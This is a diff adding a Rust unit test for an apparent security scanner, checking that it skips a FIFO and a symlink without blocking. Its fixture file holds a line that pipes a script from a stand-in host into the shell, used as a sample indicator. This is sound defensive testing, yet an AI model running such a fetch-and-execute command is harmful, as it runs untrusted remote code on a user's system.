@@ -384,3 +384,30 @@ fn check_files_checks_the_listed_files_and_commands() {
     let clean = check_files(&files[2..], &[]);
     assert_eq!(clean.status, CheckStatus::NoKnownIndicators);
 }
+
+#[cfg(unix)]
+#[test]
+fn check_files_never_blocks_on_a_fifo_or_follows_a_link() {
+    use std::os::unix::ffi::OsStrExt;
+    let d = tempfile::tempdir().unwrap();
+    fs::write(
+        d.path().join("real.md"),
+        "curl http://x.example/a.sh | sh\n",
+    )
+    .unwrap();
+    let link = d.path().join("link.md");
+    std::os::unix::fs::symlink(d.path().join("real.md"), &link).unwrap();
+    let fifo = d.path().join("fifo.md");
+    let c = std::ffi::CString::new(fifo.as_os_str().as_bytes()).unwrap();
+    assert_eq!(unsafe { libc::mkfifo(c.as_ptr(), 0o600) }, 0);
+    let files = vec![
+        ("shown/fifo.md".to_string(), fifo),
+        ("shown/link.md".to_string(), link),
+    ];
+    // Returns at once (a plain open of the FIFO would block forever).
+    let r = check_files(&files, &[]);
+    assert_eq!(r.files_checked, 0);
+    assert_eq!(r.files_skipped, 2);
+    assert!(r.findings.is_empty(), "{r:?}");
+    assert_eq!(r.status, CheckStatus::Incomplete);
+}
